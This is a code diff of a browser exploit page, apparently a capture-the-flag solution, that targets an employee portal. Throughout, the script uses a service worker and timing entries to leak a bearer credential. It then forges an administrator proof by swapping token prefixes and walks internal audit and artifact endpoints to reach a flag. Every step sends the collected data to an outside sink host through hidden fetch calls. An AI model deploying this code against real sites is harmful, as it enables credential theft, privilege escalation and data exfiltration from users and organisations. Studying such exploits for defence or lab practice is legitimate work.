@@ -4,72 +4,79 @@ const seen=[];
 function send(k,v){
   const s=k+" :: "+(typeof v==="string"?v:JSON.stringify(v));
   seen.push(s); document.getElementById("o").textContent=seen.join("\n");
-  for(const part of (s.match(/[\s\S]{1,1200}/g)||[s])){
-    try{fetch(SINK+"?d="+encodeURIComponent(part),{mode:"no-cors"});}catch(e){}
+  for(const p of (s.match(/[\s\S]{1,1200}/g)||[s])){
+    try{fetch(SINK+"?d="+encodeURIComponent(p),{mode:"no-cors"});}catch(e){}
   }
 }
-const stv=(e)=>{try{const a=e&&e.serverTiming;return (a&&a.length)?a.map(x=>x.name+"="+x.description):null;}catch(err){return "err:"+err;}};
-async function j(u,o){const r=await fetch(u,Object.assign({credentials:"include"},o||{}));let b="";try{b=await r.text();}catch(e){}return {s:r.status,b:b};}
+const stv=(e)=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "err:"+err;}};
+async function j(u,o){const r=await fetch(u,Object.assign({credentials:"include"},o||{}));let b="";try{b=await r.text();}catch(e){}return {s:r.status,b:b.slice(0,400)};}
+
+let CRED=null;
+function grab(x){
+  const m=String(x).match(/profile=([^"\],]+)/);
+  if(m&&!/redacted/.test(m[1])) CRED=m[1].replace(/^"|"$/g,"");
+}
 
 (async()=>{
  try{
   send("ua",navigator.userAgent);
-  // ---- 1. leak the profile credential out of Server-Timing
-  await navigator.serviceWorker.register("sw.js",{scope:"./"});
+  const reg=await navigator.serviceWorker.register("sw.js",{scope:"./"});
   await navigator.serviceWorker.ready;
+  navigator.serviceWorker.addEventListener("message",(e)=>{ send("swmsg",e.data); grab(JSON.stringify(e.data)); });
   send("sw","ready");
-  let cred=null;
+
   for(const user of ["alice","dana","bob","charlie"]){
     const t=PORTAL+"/api/profile/search?username="+user;
-    await new Promise(res=>{
-      const f=document.createElement("iframe"); f.style.display="none";
-      f.src="nav-probe?t="+encodeURIComponent(t);
-      f.onload=()=>{ try{
-          const w=f.contentWindow, nav=w.performance.getEntriesByType("navigation")[0];
-          const v=stv(nav); send("nav:"+user,v);
-          if(v) for(const s of v){ const m=/profile=(.+)$/.exec(s); if(m&&!/redacted/.test(m[1])) cred=m[1]; }
-          for(const e of w.performance.getEntries()){ const q=stv(e); if(q) send("entry:"+user,[e.name.slice(-60),q]); }
-      }catch(err){send("nav-err:"+user,String(err));} res(); };
-      setTimeout(res,7000); document.body.append(f);
-    });
-    if(cred) break;
+    // A) plain fetch from the page + its resource timing
+    try{ const r=await fetch(t,{credentials:"include"});
+      send("fetch:"+user,{s:r.status,hdr:[...r.headers.entries()].map(a=>a.join(": "))});
+      await new Promise(x=>setTimeout(x,300));
+      const e=performance.getEntriesByName(t).pop(); const v=stv(e); send("restiming:"+user,v); if(v) grab(JSON.stringify(v));
+    }catch(e){ send("fetch-err:"+user,String(e)); }
+    // B) ask the service worker to fetch it and report what IT can see
+    if(navigator.serviceWorker.controller){
+      navigator.serviceWorker.controller.postMessage({probe:t});
+      await new Promise(x=>setTimeout(x,1500));
+    }
+    // C) SW-handled navigation, then read the SW's own timing (posted back)
+    await new Promise(res=>{ const f=document.createElement("iframe"); f.style.display="none";
+      f.src="nav-probe?t="+encodeURIComponent(t); f.onload=()=>res(); setTimeout(res,5000); document.body.append(f); });
+    await new Promise(x=>setTimeout(x,600));
+    if(CRED) break;
   }
-  send("CRED",cred||"(none)");
-  if(!cred){ send("stop","no credential"); return; }
-  const A={headers:{Authorization:"Bearer "+cred}};
-  // ---- 2. who are we, and what employee do we review
+  send("CRED",CRED||"(none)");
+  if(!CRED) return;
+
+  const A={headers:{Authorization:"Bearer "+CRED}};
   const me=await j(PORTAL+"/api/profile/me",A); send("me",me);
-  const eid=(me.b.match(/"employee_id"\s*:\s*"([^"]+)"/)||[])[1]
-         || (me.b.match(/"target[_a-z]*"\s*:\s*"([^"]+)"/)||[])[1];
-  send("eid",eid||"(none)");
-  const ids=[eid].concat(["1","2","3","admin","emp_admin"]).filter(Boolean);
-  // ---- 3. previous verification reference -> administrator proof (same suffix)
+  const ids=[]; const m1=me.b.match(/"[a-z_]*employee_id"\s*:\s*"([^"]+)"/); if(m1) ids.push(m1[1]);
+  for(const x of (me.b.match(/emp[_A-Za-z0-9-]*/g)||[])) if(ids.indexOf(x)<0) ids.push(x);
+  ["1","2","3","admin"].forEach(x=>ids.push(x));
+  send("ids",ids);
+
   let audit=null;
   for(const id of ids){
     const n=await j(PORTAL+"/api/profile/audit-note?employee_id="+encodeURIComponent(id),A);
     send("note:"+id,n);
-    const vrf=(n.b.match(/vrf_[A-Za-z0-9_-]+/)||[])[0];
-    if(!vrf) continue;
-    const proof="apr_"+vrf.slice(4);
+    const vrf=(n.b.match(/vrf_[A-Za-z0-9_-]+/)||[])[0]; if(!vrf) continue;
     const v=await j(PORTAL+"/api/admin/verify",{method:"POST",
-      headers:{Authorization:"Bearer "+cred,"Content-Type":"application/json"},
-      body:JSON.stringify({employee_id:id,proof:proof})});
+      headers:{Authorization:"Bearer "+CRED,"Content-Type":"application/json"},
+      body:JSON.stringify({employee_id:id,proof:"apr_"+vrf.slice(4)})});
     send("verify:"+id,v);
-    const a=(v.b.match(/\b[a-z]{3}_[A-Za-z0-9_-]{8,}/g)||[]).filter(x=>!x.startsWith("vrf_")&&!x.startsWith("apr_"));
-    if(a.length){ audit=a[0]; break; }
+    const cands=(v.b.match(/[a-z]{3}_[A-Za-z0-9_-]{6,}/g)||[]).filter(x=>!/^(vrf|apr)_/.test(x));
+    if(cands.length){ audit=cands[0]; break; }
   }
-  send("AUDIT",audit||"(none)");
-  if(!audit) return;
-  // ---- 4. audit record -> artifact -> flag
+  send("AUDIT",audit||"(none)"); if(!audit) return;
+
   const H={headers:{Authorization:"Bearer "+audit}};
-  const rec=await j(PORTAL+"/api/internal/audit/"+encodeURIComponent(audit),H);
-  send("record",rec);
-  for(const art of (rec.b.match(/\b(?:art|atf|artifact)[A-Za-z0-9_-]*\b/g)||[]).concat((rec.b.match(/"artifact[_a-z]*"\s*:\s*"([^"]+)"/g)||[]))){
-    const a=await j(PORTAL+"/api/internal/artifacts/"+encodeURIComponent(art.replace(/.*"([^"]+)"$/,"$1")),H);
+  const rec=await j(PORTAL+"/api/internal/audit/"+encodeURIComponent(audit),H); send("record",rec);
+  let f=(rec.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f){ send("FLAG",f); return; }
+  for(const art of (rec.b.match(/"[a-z_]*artifact[a-z_]*"\s*:\s*"([^"]+)"/g)||[]).map(s=>s.replace(/.*"([^"]+)"$/,"$1"))
+                   .concat(rec.b.match(/art_[A-Za-z0-9_-]+/g)||[])){
+    const a=await j(PORTAL+"/api/internal/artifacts/"+encodeURIComponent(art),H);
     send("artifact:"+art,a);
-    const f=(a.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f){ send("FLAG",f); return; }
+    f=(a.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f){ send("FLAG",f); return; }
   }
-  const f2=(rec.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f2) send("FLAG",f2);
  }catch(e){ send("fatal",String(e)); }
 })();
 </script>
